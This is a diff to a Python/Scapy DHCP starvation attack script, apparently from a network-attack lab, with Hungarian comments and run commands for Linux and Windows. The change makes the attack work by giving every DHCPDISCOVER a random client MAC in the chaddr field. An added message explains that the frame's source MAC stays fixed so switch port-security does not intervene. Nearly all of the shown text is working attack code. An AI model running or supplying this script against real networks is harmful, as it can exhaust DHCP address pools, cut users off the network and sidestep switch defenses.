@@ -5,10 +5,16 @@ Futtatás (Linux/macOS): sudo python dhcp_starve.py eth0 250
 Futtatás (Windows): emelt PowerShellben
   & .\.venv\Scripts\python.exe attacker\dhcp_starve.py "Ethernet" 250
 """
-import random, struct, sys
+import random, sys
 from scapy.all import Ether, IP, UDP, BOOTP, DHCP, sendp, conf
 
 from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
+
+def rand_client_mac():
+    """Véletlen 6 bájtos ügyfél-MAC a BOOTP.chaddr-hoz (a DHCP szerver
+    az első 6 bájtot használja kliens-azonosítóként)."""
+    return bytes(random.getrandbits(8) for _ in range(6))
 
 
 def main():
@@ -19,9 +25,11 @@ def main():
     conf.iface = iface
     real_mac = mac_of(iface)
     print(f"[*] {n} DHCPDISCOVER különböző ügyfél-MAC-okkal a(z) {iface}-n...")
+    print("    (a keret L2 forrás-MAC-je változatlan, így a port-security nem lép közbe)")
     for i in range(n):
-        chaddr = (bytes.fromhex(real_mac.replace(":", "")) +
-                  struct.pack(">IH", i, 0)).ljust(16, b"\x00")[:16]
+        # A BOOTP hlen=6, ezért a szerver csak az első 6 bájtot nézi:
+        # ott minden DISCOVERnek más MAC-nak kell lennie.
+        chaddr = rand_client_mac().ljust(16, b"\x00")
         sendp(Ether(dst="ff:ff:ff:ff:ff:ff", src=real_mac) /
               IP(src="0.0.0.0", dst="255.255.255.255") / UDP(sport=68, dport=67) /
               BOOTP(chaddr=chaddr, xid=random.randint(1, 2**32 - 1), flags=0x8000) /
